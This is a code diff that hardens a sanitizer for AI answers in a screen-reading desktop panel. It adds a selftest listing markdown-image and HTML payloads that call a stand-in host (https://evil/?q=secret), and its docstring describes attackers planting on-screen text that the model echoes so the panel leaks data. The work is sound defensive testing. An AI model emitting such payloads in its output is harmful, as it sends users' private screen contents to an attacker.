@@ -81,8 +81,11 @@ def private_dir(path):
 
 def sanitize(answer):
     """Answers can echo text an attacker put on screen. Images and HTML would make the panel fetch a URL
-    that could carry what's on your screen, so images become plain links and HTML tags are dropped."""
-    return re.sub(r"<[A-Za-z!/?][^>]*>", "", answer.replace("![", "["))
+    that could carry what's on your screen, so every < is escaped (no HTML at all) and images become plain links."""
+    answer = answer.replace("<", "&lt;")
+    while "![" in answer:  # repeat: "!![" becomes "![" after one pass
+        answer = answer.replace("![", "[")
+    return answer
 
 
 def hyprctl(what):
@@ -1115,9 +1118,10 @@ def selftest():
     assert question("NOTIFY: hi")[1] == ("missing",) and question("C")[1] == ("missing",)
     assert "(none yet)" in rule([]) and "\n- Q1?\n" in rule(["Q1?"])
 
-    assert sanitize("see ![x](https://evil/?q=secret) and <img src=https://evil/a>!") == "see [x](https://evil/?q=secret) and !"
-    assert sanitize("2 < 3 and 5 > 4") == "2 < 3 and 5 > 4", "comparisons stay"
-    assert sanitize('<table background="https://evil/">hi</table>') == "hi"
+    for attack in ["![x](https://evil/?q=secret)", "!<b>[x](https://evil/)", "!![x](https://evil/)", "![x][r]\n\n[r]: https://evil/",
+                   "<img src=https://evil/a>", '<table background="https://evil/">hi</table>', "!<!-- -->[x](https://evil/)"]:
+        clean = sanitize(attack)
+        assert "![" not in clean and "<" not in clean, attack
     assert len(eye_pixmap(22, True)) == 22 * 22 * 4
     print("selftest ok")
 
